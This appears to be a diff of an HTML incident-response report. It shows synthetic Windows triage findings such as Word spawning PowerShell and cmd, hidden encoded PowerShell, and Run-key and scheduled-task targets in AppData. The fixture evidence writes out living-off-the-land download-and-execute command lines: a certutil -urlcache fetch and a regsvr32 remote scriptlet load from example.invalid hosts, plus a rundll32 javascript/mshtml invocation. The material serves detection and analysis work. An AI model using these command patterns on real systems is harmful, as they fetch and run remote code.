-<p>Artifacts: <a href="#artifact-00000000-0000-0000-0000-000000000582">00000000-0000-0000-0000-000000000582</a>, <a href="#artifact-00000000-0000-0000-0000-00000000058d">00000000-0000-0000-0000-00000000058d</a> · PIDs: 410, 421</p>
-<details><summary>Evidence · parent.created_at</summary><p>Captured parent creation time required for a temporally consistent tree link.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000582</code></p><pre>&#34;2026-09-17T14:00:01+00:00&#34;</pre></details><details><summary>Evidence · parent.executable</summary><p>Captured parent identity used for case-insensitive basename matching.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000582</code></p><pre>&#34;C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE&#34;</pre></details><details><summary>Evidence · child.command_line</summary><p>Captured child argv tokens preserved as evidence; no token was executed.</p><p>Artifact: <code>00000000-0000-0000-0000-00000000058d</code></p><pre>[
-  &#34;C:\\Windows\\System32\\cmd.exe&#34;,
-  &#34;/c&#34;,
-  &#34;echo&#34;,
-  &#34;Synthetic fixture only&#34;
-]</pre></details><details><summary>Evidence · child.created_at</summary><p>Captured child creation time required for a temporally consistent tree link.</p><p>Artifact: <code>00000000-0000-0000-0000-00000000058d</code></p><pre>&#34;2026-09-17T14:00:03+00:00&#34;</pre></details><details><summary>Evidence · child.executable</summary><p>Captured direct-child identity used for basename matching.</p><p>Artifact: <code>00000000-0000-0000-0000-00000000058d</code></p><pre>&#34;C:\\Windows\\System32\\cmd.exe&#34;</pre></details><details><summary>Evidence · relationship</summary><p>The deterministic tree linked both collected records directly.</p><p>Artifact: <code>00000000-0000-0000-0000-00000000058d</code></p><pre>&#34;direct child of PID 410&#34;</pre></details>
-<h4>Correlation context</h4><p class="muted">Associations only; not additional findings or proof of historical ownership.</p><dl>
-<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000582">WINWORD.EXE (PID 410)</a>, <a href="#artifact-00000000-0000-0000-0000-00000000058d">cmd.exe (PID 421)</a></dd><dt>Ancestors</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a></dd><dt>Immediate children</dt><dd><a href="#artifact-00000000-0000-0000-0000-00000000058c">powershell.exe (PID 420)</a>, <a href="#artifact-00000000-0000-0000-0000-00000000058e">wscript.exe (PID 422)</a></dd>
-<dt>Connections</dt><dd>none</dd></dl>
-</article><article id="finding-04cdf928-2109-52cb-83a4-189b3f8a98a3">
-<span class="status medium">medium</span> <code>IRS-P006</code><h3>Process executable in TEMP</h3><p>The captured executable path is in an identified TEMP directory. Installers and updaters commonly execute there, so the location warrants review but is not a trust conclusion.</p>
-
-<h4>What to check next</h4><ol><li>Check whether an install or update was running.</li><li>Check the file&#39;s signature and creation time.</li><li>Identify what started it.</li></ol>
-
-<p>Artifacts: <a href="#artifact-00000000-0000-0000-0000-000000000596">00000000-0000-0000-0000-000000000596</a> · PIDs: 430</p>
-<details><summary>Evidence · executable</summary><p>Captured executable path required by this location rule.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000596</code></p><pre>&#34;C:\\Users\\ExampleUser\\AppData\\Local\\Temp\\example-installer.exe&#34;</pre></details><details><summary>Evidence · path_basis</summary><p>Classifier basis; this makes no ACL, trust, or existence claim.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000596</code></p><pre>&#34;The normalized path is within a captured temp root; this is a lexical location hint, not an ACL or trust decision.&#34;</pre></details><details><summary>Evidence · normalized_path</summary><p>Lexically normalized Windows path derived only from captured context.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000596</code></p><pre>&#34;c:\\users\\exampleuser\\appdata\\local\\temp\\example-installer.exe&#34;</pre></details>
-<h4>Correlation context</h4><p class="muted">Associations only; not additional findings or proof of historical ownership.</p><dl>
-<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000596">example-installer.exe (PID 430)</a></dd><dt>Ancestors</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a></dd><dt>Immediate children</dt><dd>none</dd>
-<dt>Connections</dt><dd>none</dd></dl>
-</article><article id="finding-88fc97da-e34f-5d70-bf68-7b8c57c26985">
-<span class="status medium">medium</span> <code>IRS-P008</code><h3>Certutil remote forced retrieval</h3><p>Certutil combined -urlcache and forced retrieval with a standalone HTTP(S) source. Legitimate certificate administration can fetch remote material, so review the source and workflow.</p>
-<p>MITRE technique: T1105 Ingress Tool Transfer</p>
-<h4>What to check next</h4><ol><li>Check the source address against approved sites without opening it.</li><li>Locate the output file and record its hash.</li><li>Identify who ran the command.</li></ol>
-
-<p>Artifacts: <a href="#artifact-00000000-0000-0000-0000-0000000005a0">00000000-0000-0000-0000-0000000005a0</a> · PIDs: 440</p>
-<details><summary>Evidence · command_line</summary><p>Captured argv tokens preserved as evidence; no token was executed.</p><p>Artifact: <code>00000000-0000-0000-0000-0000000005a0</code></p><pre>[
-  &#34;C:\\Windows\\System32\\certutil.exe&#34;,
-  &#34;-urlcache&#34;,
-  &#34;-split&#34;,
-  &#34;-f&#34;,
-  &#34;https://downloads.example.invalid/sample.txt&#34;,
-  &#34;C:\\IRSnapshotFixtures\\sample.txt&#34;
-]</pre></details><details><summary>Evidence · executable</summary><p>Captured executable path; it is not a publisher or signature assertion.</p><p>Artifact: <code>00000000-0000-0000-0000-0000000005a0</code></p><pre>&#34;C:\\Windows\\System32\\certutil.exe&#34;</pre></details><details><summary>Evidence · download_options</summary><p>Exact supported certutil option tokens found in captured argv.</p><p>Artifact: <code>00000000-0000-0000-0000-0000000005a0</code></p><pre>[
-  &#34;-urlcache&#34;,
-  &#34;-split&#34;,
-  &#34;-f&#34;
-]</pre></details><details><summary>Evidence · remote_source</summary><p>Standalone HTTP(S) URLCache positional source after supported no-value flags.</p><p>Artifact: <code>00000000-0000-0000-0000-0000000005a0</code></p><pre>&#34;https://downloads.example.invalid/sample.txt&#34;</pre></details>
-<h4>Correlation context</h4><p class="muted">Associations only; not additional findings or proof of historical ownership.</p><dl>
-<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-0000000005a0">certutil.exe (PID 440)</a></dd><dt>Ancestors</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a></dd><dt>Immediate children</dt><dd>none</dd>
-<dt>Connections</dt><dd>none</dd></dl>
-</article><article id="finding-f176aa58-0223-573f-a24b-2b7b96172e38">
-<span class="status medium">medium</span> <code>IRS-R001</code><h3>Run-key target in a user-writable directory</h3><p>A Run-key command has an explicit executable or supported script target in a conventional user-writable location identified from captured roots. This is a lexical heuristic; legitimate logon software can use the same locations.</p>
-<p>MITRE technique: T1547.001 Registry Run Keys / Startup Folder</p>
-<h4>What to check next</h4><ol><li>Confirm the program with the account owner.</li><li>Check the target&#39;s signature and creation time.</li><li>Check whether it is running now.</li></ol>
-
-<p>Artifacts: <a href="#artifact-00000000-0000-0000-0000-000000000008">00000000-0000-0000-0000-000000000008</a> · PIDs: none</p>
-<details><summary>Evidence · entry_name</summary><p>Captured Run-key value name.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000008</code></p><pre>&#34;ExampleStartup&#34;</pre></details><details><summary>Evidence · owner_sid</summary><p>Captured owner SID used only for owner-scoped environment expansion.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000008</code></p><pre>&#34;S-1-5-21-100-200-300-1001&#34;</pre></details><details><summary>Evidence · location</summary><p>Captured registry location and owner scope.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000008</code></p><pre>&#34;HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run&#34;</pre></details><details><summary>Evidence · path_basis</summary><p>Lexical comparison against captured endpoint roots; this is not an ACL, publisher, or trust conclusion.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000008</code></p><pre>&#34;The normalized path is within a captured appdata root; this is a lexical location hint, not an ACL or trust decision.&#34;</pre></details><details><summary>Evidence · command</summary><p>Original Run-key command; it was not executed or rewritten.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000008</code></p><pre>&#34;\&#34;%APPDATA%\\ExampleVendor\\startup.exe\&#34; --synthetic&#34;</pre></details><details><summary>Evidence · interpreted_target</summary><p>The explicit executable or supported script target retained from evidence.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000008</code></p><pre>&#34;%APPDATA%\\ExampleVendor\\startup.exe&#34;</pre></details><details><summary>Evidence · target_provenance</summary><p>The parser records how the target was obtained without executing it.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000008</code></p><pre>&#34;raw_command_executable&#34;</pre></details>
-<h4>Correlation context</h4><p class="muted">Associations only; not additional findings or proof of historical ownership.</p><dl>
-<dt>Processes</dt><dd>none</dd><dt>Ancestors</dt><dd>none</dd><dt>Immediate children</dt><dd>none</dd>
-<dt>Connections</dt><dd>none</dd></dl>
-</article><article id="finding-b11b19bc-012b-59a9-bc56-0c61dc82687b">
-<span class="status medium">medium</span> <code>IRS-R002</code><h3>Scheduled-task target in AppData or TEMP</h3><p>One or more scheduled-task actions have an explicit executable or supported script target in conventional AppData or TEMP locations identified from captured roots. This is a lexical heuristic; legitimate per-user automation can use these locations.</p>
-<p>MITRE technique: T1053.005 Scheduled Task</p>
-<h4>What to check next</h4><ol><li>Review the task&#39;s author, triggers and account.</li><li>Inspect the target file.</li><li>Check task history for past runs.</li></ol>
-
-<p>Artifacts: <a href="#artifact-00000000-0000-0000-0000-000000000006">00000000-0000-0000-0000-000000000006</a> · PIDs: none</p>
-<details><summary>Evidence · enabled</summary><p>Captured enabled state; disabled tasks remain inventory and findings.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000006</code></p><pre>false</pre></details><details><summary>Evidence · task_path</summary><p>Captured full task namespace path.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000006</code></p><pre>&#34;\\Examples\\&#34;</pre></details><details><summary>Evidence · name</summary><p>Captured task name.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000006</code></p><pre>&#34;ExampleTask&#34;</pre></details><details><summary>Evidence · principal</summary><p>Captured task principal; no SID is inferred from this name.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000006</code></p><pre>&#34;ExampleUser&#34;</pre></details><details><summary>Evidence · state</summary><p>Captured task state; it is not evidence that the task ran.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000006</code></p><pre>&#34;Disabled&#34;</pre></details><details><summary>Evidence · actions[0].path_basis</summary><p>Lexical comparison against captured endpoint roots; this is not an ACL, publisher, or trust conclusion.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000006</code></p><pre>&#34;The normalized path is within a captured appdata root; this is a lexical location hint, not an ACL or trust decision.&#34;</pre></details><details><summary>Evidence · actions[1].path_basis</summary><p>Lexical comparison against captured endpoint roots; this is not an ACL, publisher, or trust conclusion.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000006</code></p><pre>&#34;The normalized path is within a captured temp root; this is a lexical location hint, not an ACL or trust decision.&#34;</pre></details><details><summary>Evidence · actions[0].executable</summary><p>Original separately collected task executable field.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000006</code></p><pre>&#34;C:\\Users\\ExampleUser\\AppData\\Roaming\\ExampleVendor\\scheduled.exe&#34;</pre></details><details><summary>Evidence · actions[1].executable</summary><p>Original separately collected task executable field.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000006</code></p><pre>&#34;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&#34;</pre></details><details><summary>Evidence · actions[0].arguments</summary><p>Original task argument string; it was not executed.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000006</code></p><pre>&#34;--synthetic&#34;</pre></details><details><summary>Evidence · actions[1].arguments</summary><p>Original task argument string; it was not executed.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000006</code></p><pre>&#34;-NoProfile -File \&#34;C:\\Users\\ExampleUser\\AppData\\Local\\Temp\\example script.ps1\&#34;&#34;</pre></details><details><summary>Evidence · actions[0].target</summary><p>The explicit executable or supported script target retained from evidence.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000006</code></p><pre>&#34;C:\\Users\\ExampleUser\\AppData\\Roaming\\ExampleVendor\\scheduled.exe&#34;</pre></details><details><summary>Evidence · actions[1].target</summary><p>The explicit executable or supported script target retained from evidence.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000006</code></p><pre>&#34;C:\\Users\\ExampleUser\\AppData\\Local\\Temp\\example script.ps1&#34;</pre></details><details><summary>Evidence · actions[0].target_provenance</summary><p>The parser records how the target was obtained without executing it.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000006</code></p><pre>&#34;task_action_executable&#34;</pre></details><details><summary>Evidence · actions[1].target_provenance</summary><p>The parser records how the target was obtained without executing it.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000006</code></p><pre>&#34;powershell_file&#34;</pre></details><details><summary>Evidence · actions[0].index</summary><p>Zero-based index of this matching action in captured order.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000006</code></p><pre>0</pre></details><details><summary>Evidence · actions[1].index</summary><p>Zero-based index of this matching action in captured order.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000006</code></p><pre>1</pre></details>
-<h4>Correlation context</h4><p class="muted">Associations only; not additional findings or proof of historical ownership.</p><dl>
-<dt>Processes</dt><dd>none</dd><dt>Ancestors</dt><dd>none</dd><dt>Immediate children</dt><dd>none</dd>
-<dt>Connections</dt><dd>none</dd></dl>
-</article><article id="finding-80318a62-4c83-58a6-b14f-05b6a0204841">
-<span class="status low">low</span> <code>IRS-P002</code><h3>PowerShell hidden window</h3><p>A PowerShell host explicitly requested a hidden window. Legitimate background automation also uses hidden windows, so this is a review hint rather than a verdict.</p>
-<p>MITRE technique: T1564.003 Hidden Window</p>
-<h4>What to check next</h4><ol><li>Read the full command line, and the decoded text under IRS-P001 if present.</li><li>Check what started it.</li><li>Look for a matching scheduled task or logon script.</li></ol>
-
-<p>Artifacts: <a href="#artifact-00000000-0000-0000-0000-00000000058c">00000000-0000-0000-0000-00000000058c</a> · PIDs: 420</p>
-<details><summary>Evidence · command_line</summary><p>Captured argv tokens preserved as evidence; no token was executed.</p><p>Artifact: <code>00000000-0000-0000-0000-00000000058c</code></p><pre>[
-  &#34;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&#34;,
-  &#34;-NoProfile&#34;,
-  &#34;-EncodedCommand&#34;,
-  &#34;VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAFMAeQBuAHQAaABlAHQAaQBjACAAZgBpAHgAdAB1AHIAZQAgAG8AbgBsAHkAIgA=&#34;,
-  &#34;-WindowStyle&#34;,
-  &#34;Hidden&#34;
-]</pre></details><details><summary>Evidence · executable</summary><p>Captured executable path; it is not a publisher or signature assertion.</p><p>Artifact: <code>00000000-0000-0000-0000-00000000058c</code></p><pre>&#34;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&#34;</pre></details><details><summary>Evidence · host_option</summary><p>Parsed PowerShell host option &#39;windowstyle&#39; at argv index 4; its value is shown as captured.</p><p>Artifact: <code>00000000-0000-0000-0000-00000000058c</code></p><pre>[
-  &#34;-WindowStyle&#34;,
-  &#34;Hidden&#34;
-]</pre></details>
-<h4>Correlation context</h4><p class="muted">Associations only; not additional findings or proof of historical ownership.</p><dl>
-<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-00000000058c">powershell.exe (PID 420)</a></dd><dt>Ancestors</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a>, <a href="#artifact-00000000-0000-0000-0000-000000000582">WINWORD.EXE (PID 410)</a></dd><dt>Immediate children</dt><dd>none</dd>
-<dt>Connections</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000003">00000000-0000-0000-0000-000000000003</a></dd></dl>
-</article><article id="finding-55ecfe38-312d-587e-97ae-4a1560f2527e">
-<span class="status low">low</span> <code>IRS-P007</code><h3>Process executable in AppData</h3><p>The captured executable is in AppData, outside the conventional Local AppData Programs subtree and any more-specific TEMP classification. Legitimate per-user applications commonly use AppData; this lexical heuristic does not measure trust or ACLs.</p>
-
-<h4>What to check next</h4><ol><li>Identify the application and whether the user installed it.</li><li>Check the file&#39;s signature.</li><li>Look for a startup entry pointing to it.</li></ol>
-
-<p>Artifacts: <a href="#artifact-00000000-0000-0000-0000-000000000597">00000000-0000-0000-0000-000000000597</a> · PIDs: 431</p>
-<details><summary>Evidence · executable</summary><p>Captured executable path required by this location rule.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000597</code></p><pre>&#34;C:\\Users\\ExampleUser\\AppData\\Roaming\\ExampleVendor\\example-agent.exe&#34;</pre></details><details><summary>Evidence · path_basis</summary><p>Classifier basis; this makes no ACL, trust, or existence claim.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000597</code></p><pre>&#34;The normalized path is within a captured appdata root; this is a lexical location hint, not an ACL or trust decision.&#34;</pre></details><details><summary>Evidence · normalized_path</summary><p>Lexically normalized Windows path derived only from captured context.</p><p>Artifact: <code>00000000-0000-0000-0000-000000000597</code></p><pre>&#34;c:\\users\\exampleuser\\appdata\\roaming\\examplevendor\\example-agent.exe&#34;</pre></details>
-<h4>Correlation context</h4><p class="muted">Associations only; not additional findings or proof of historical ownership.</p><dl>
-<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000597">example-agent.exe (PID 431)</a></dd><dt>Ancestors</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a></dd><dt>Immediate children</dt><dd>none</dd>
-<dt>Connections</dt><dd>none</dd></dl>
-</article>
-</section>
-<section id="ancestry"><h2>Process ancestry</h2><p>Reported PPIDs and creation times inform parent links. Unverified, missing, newer-parent and cycle-broken links retain uncertainty. The flat traversal is labelled by depth; associations do not transfer suspicion.</p>
-<div class="table-wrap"><table><thead><tr><th scope="col">Process / depth</th><th scope="col">Reported PPID</th><th scope="col">Parent status</th><th scope="col">Associated parent</th></tr></thead><tbody>
-<tr><td><span class="depth">Depth 0</span><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a></td><td>100</td><td>missing</td><td>none</td></tr><tr><td><span class="depth">Depth 1</span><a href="#artifact-00000000-0000-0000-0000-000000000582">WINWORD.EXE (PID 410)</a></td><td>400</td><td>linked</td><td>explorer.exe (PID 400)</td></tr><tr><td><span class="depth">Depth 2</span><a href="#artifact-00000000-0000-0000-0000-00000000058c">powershell.exe (PID 420)</a></td><td>410</td><td>linked</td><td>WINWORD.EXE (PID 410)</td></tr><tr><td><span class="depth">Depth 2</span><a href="#artifact-00000000-0000-0000-0000-00000000058d">cmd.exe (PID 421)</a></td><td>410</td><td>linked</td><td>WINWORD.EXE (PID 410)</td></tr><tr><td><span class="depth">Depth 2</span><a href="#artifact-00000000-0000-0000-0000-00000000058e">wscript.exe (PID 422)</a></td><td>410</td><td>linked</td><td>WINWORD.EXE (PID 410)</td></tr><tr><td><span class="depth">Depth 1</span><a href="#artifact-00000000-0000-0000-0000-000000000596">example-installer.exe (PID 430)</a></td><td>400</td><td>linked</td><td>explorer.exe (PID 400)</td></tr><tr><td><span class="depth">Depth 1</span><a href="#artifact-00000000-0000-0000-0000-000000000597">example-agent.exe (PID 431)</a></td><td>400</td><td>linked</td><td>explorer.exe (PID 400)</td></tr><tr><td><span class="depth">Depth 1</span><a href="#artifact-00000000-0000-0000-0000-0000000005a0">certutil.exe (PID 440)</a></td><td>400</td><td>linked</td><td>explorer.exe (PID 400)</td></tr><tr><td><span class="depth">Depth 1</span><a href="#artifact-00000000-0000-0000-0000-0000000005a1">rundll32.exe (PID 441)</a></td><td>400</td><td>linked</td><td>explorer.exe (PID 400)</td></tr><tr><td><span class="depth">Depth 1</span><a href="#artifact-00000000-0000-0000-0000-0000000005a2">regsvr32.exe (PID 442)</a></td><td>400</td><td>linked</td><td>explorer.exe (PID 400)</td></tr>
+<section id="ancestry"><h2>Appendix B. Process relationships</h2><p>Windows records which program started another. A link is marked when it could not be confirmed. A link to a program named in a finding is not a finding in itself.</p>
+<div class="table-wrap"><table class="stack anc"><thead><tr><th scope="col">Program</th><th scope="col">Parent PID</th><th scope="col">Link</th><th scope="col">Started by</th></tr></thead><tbody>
+<tr><td data-label="Program"><span class="depth">Depth 0</span><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a></td><td data-label="Parent PID">100</td><td data-label="Link">Missing</td><td data-label="Started by">none</td></tr><tr><td data-label="Program"><span class="depth">Depth 1</span><a href="#artifact-00000000-0000-0000-0000-000000000582">WINWORD.EXE (PID 410)</a></td><td data-label="Parent PID">400</td><td data-label="Link">Linked</td><td data-label="Started by">explorer.exe (PID 400)</td></tr><tr><td data-label="Program"><span class="depth">Depth 2</span><a href="#artifact-00000000-0000-0000-0000-00000000058c">powershell.exe (PID 420)</a></td><td data-label="Parent PID">410</td><td data-label="Link">Linked</td><td data-label="Started by">WINWORD.EXE (PID 410)</td></tr><tr><td data-label="Program"><span class="depth">Depth 2</span><a href="#artifact-00000000-0000-0000-0000-00000000058d">cmd.exe (PID 421)</a></td><td data-label="Parent PID">410</td><td data-label="Link">Linked</td><td data-label="Started by">WINWORD.EXE (PID 410)</td></tr><tr><td data-label="Program"><span class="depth">Depth 2</span><a href="#artifact-00000000-0000-0000-0000-00000000058e">wscript.exe (PID 422)</a></td><td data-label="Parent PID">410</td><td data-label="Link">Linked</td><td data-label="Started by">WINWORD.EXE (PID 410)</td></tr><tr><td data-label="Program"><span class="depth">Depth 1</span><a href="#artifact-00000000-0000-0000-0000-000000000596">example-installer.exe (PID 430)</a></td><td data-label="Parent PID">400</td><td data-label="Link">Linked</td><td data-label="Started by">explorer.exe (PID 400)</td></tr><tr><td data-label="Program"><span class="depth">Depth 1</span><a href="#artifact-00000000-0000-0000-0000-000000000597">example-agent.exe (PID 431)</a></td><td data-label="Parent PID">400</td><td data-label="Link">Linked</td><td data-label="Started by">explorer.exe (PID 400)</td></tr><tr><td data-label="Program"><span class="depth">Depth 1</span><a href="#artifact-00000000-0000-0000-0000-0000000005a0">certutil.exe (PID 440)</a></td><td data-label="Parent PID">400</td><td data-label="Link">Linked</td><td data-label="Started by">explorer.exe (PID 400)</td></tr><tr><td data-label="Program"><span class="depth">Depth 1</span><a href="#artifact-00000000-0000-0000-0000-0000000005a1">rundll32.exe (PID 441)</a></td><td data-label="Parent PID">400</td><td data-label="Link">Linked</td><td data-label="Started by">explorer.exe (PID 400)</td></tr><tr><td data-label="Program"><span class="depth">Depth 1</span><a href="#artifact-00000000-0000-0000-0000-0000000005a2">regsvr32.exe (PID 442)</a></td><td data-label="Parent PID">400</td><td data-label="Link">Linked</td><td data-label="Started by">explorer.exe (PID 400)</td></tr>
 
 </tbody></table></div>
 </section>
-<section id="processes"><h2>Referenced processes</h2><p class="muted">Finding artifacts and supplied correlation context, including ancestors and children.</p>
-<details><summary>explorer.exe · PID 400 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Windows\explorer.exe</code></dd><dt>Reported creation</dt><dd>2026-09-17T14:00:00Z (UTC)</dd><dt>Observed</dt><dd>2026-09-17T14:05:00Z (UTC)</dd></dl><pre>[
-  &#34;C:\\Windows\\explorer.exe&#34;
-]</pre><a href="#artifact-00000000-0000-0000-0000-000000000578">Complete process evidence</a></details><details><summary>WINWORD.EXE · PID 410 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE</code></dd><dt>Reported creation</dt><dd>2026-09-17T14:00:01Z (UTC)</dd><dt>Observed</dt><dd>2026-09-17T14:05:00Z (UTC)</dd></dl><pre>[
-  &#34;C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE&#34;
-]</pre><a href="#artifact-00000000-0000-0000-0000-000000000582">Complete process evidence</a></details><details><summary>powershell.exe · PID 420 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</code></dd><dt>Reported creation</dt><dd>2026-09-17T14:00:02Z (UTC)</dd><dt>Observed</dt><dd>2026-09-17T14:05:00Z (UTC)</dd></dl><pre>[
-  &#34;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&#34;,
-  &#34;-NoProfile&#34;,
-  &#34;-EncodedCommand&#34;,
-  &#34;VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAFMAeQBuAHQAaABlAHQAaQBjACAAZgBpAHgAdAB1AHIAZQAgAG8AbgBsAHkAIgA=&#34;,
-  &#34;-WindowStyle&#34;,
-  &#34;Hidden&#34;
-]</pre><a href="#artifact-00000000-0000-0000-0000-00000000058c">Complete process evidence</a></details><details><summary>cmd.exe · PID 421 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Windows\System32\cmd.exe</code></dd><dt>Reported creation</dt><dd>2026-09-17T14:00:03Z (UTC)</dd><dt>Observed</dt><dd>2026-09-17T14:05:00Z (UTC)</dd></dl><pre>[
-  &#34;C:\\Windows\\System32\\cmd.exe&#34;,
-  &#34;/c&#34;,
-  &#34;echo&#34;,
-  &#34;Synthetic fixture only&#34;
-]</pre><a href="#artifact-00000000-0000-0000-0000-00000000058d">Complete process evidence</a></details><details><summary>wscript.exe · PID 422 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Windows\System32\wscript.exe</code></dd><dt>Reported creation</dt><dd>2026-09-17T14:00:04Z (UTC)</dd><dt>Observed</dt><dd>2026-09-17T14:05:00Z (UTC)</dd></dl><pre>[
-  &#34;C:\\Windows\\System32\\wscript.exe&#34;,
-  &#34;C:\\IRSnapshotFixtures\\example.vbs&#34;
-]</pre><a href="#artifact-00000000-0000-0000-0000-00000000058e">Complete process evidence</a></details><details><summary>example-installer.exe · PID 430 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Users\ExampleUser\AppData\Local\Temp\example-installer.exe</code></dd><dt>Reported creation</dt><dd>2026-09-17T14:00:05Z (UTC)</dd><dt>Observed</dt><dd>2026-09-17T14:05:00Z (UTC)</dd></dl><pre>[
-  &#34;C:\\Users\\ExampleUser\\AppData\\Local\\Temp\\example-installer.exe&#34;,
-  &#34;--synthetic&#34;
-]</pre><a href="#artifact-00000000-0000-0000-0000-000000000596">Complete process evidence</a></details><details><summary>example-agent.exe · PID 431 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Users\ExampleUser\AppData\Roaming\ExampleVendor\example-agent.exe</code></dd><dt>Reported creation</dt><dd>2026-09-17T14:00:06Z (UTC)</dd><dt>Observed</dt><dd>2026-09-17T14:05:00Z (UTC)</dd></dl><pre>[
-  &#34;C:\\Users\\ExampleUser\\AppData\\Roaming\\ExampleVendor\\example-agent.exe&#34;,
-  &#34;--synthetic&#34;
-]</pre><a href="#artifact-00000000-0000-0000-0000-000000000597">Complete process evidence</a></details><details><summary>certutil.exe · PID 440 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Windows\System32\certutil.exe</code></dd><dt>Reported creation</dt><dd>2026-09-17T14:00:07Z (UTC)</dd><dt>Observed</dt><dd>2026-09-17T14:05:00Z (UTC)</dd></dl><pre>[
-  &#34;C:\\Windows\\System32\\certutil.exe&#34;,
-  &#34;-urlcache&#34;,
-  &#34;-split&#34;,
-  &#34;-f&#34;,
-  &#34;https://downloads.example.invalid/sample.txt&#34;,
-  &#34;C:\\IRSnapshotFixtures\\sample.txt&#34;
-]</pre><a href="#artifact-00000000-0000-0000-0000-0000000005a0">Complete process evidence</a></details><details><summary>rundll32.exe · PID 441 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Windows\System32\rundll32.exe</code></dd><dt>Reported creation</dt><dd>2026-09-17T14:00:08Z (UTC)</dd><dt>Observed</dt><dd>2026-09-17T14:05:00Z (UTC)</dd></dl><pre>[
-  &#34;C:\\Windows\\System32\\rundll32.exe&#34;,
-  &#34;javascript:\&#34;..\\mshtml,RunHTMLApplication\&#34;;/* inert synthetic marker */&#34;
-]</pre><a href="#artifact-00000000-0000-0000-0000-0000000005a1">Complete process evidence</a></details><details><summary>regsvr32.exe · PID 442 · EXAMPLE-LAB\ExampleUser</summary><dl><dt>Executable</dt><dd><code>C:\Windows\System32\regsvr32.exe</code></dd><dt>Reported creation</dt><dd>2026-09-17T14:00:09Z (UTC)</dd><dt>Observed</dt><dd>2026-09-17T14:05:00Z (UTC)</dd></dl><pre>[
-  &#34;C:\\Windows\\System32\\regsvr32.exe&#34;,
-  &#34;/s&#34;,
-  &#34;/n&#34;,
-  &#34;/u&#34;,
-  &#34;/i:https://scripts.example.invalid/example.sct&#34;,
-  &#34;scrobj.dll&#34;
-]</pre><a href="#artifact-00000000-0000-0000-0000-0000000005a2">Complete process evidence</a></details>
+<section id="processes"><h2>Appendix C. Processes in findings</h2><p class="muted">Programs named in a finding, with the programs that started them and that they started.</p>
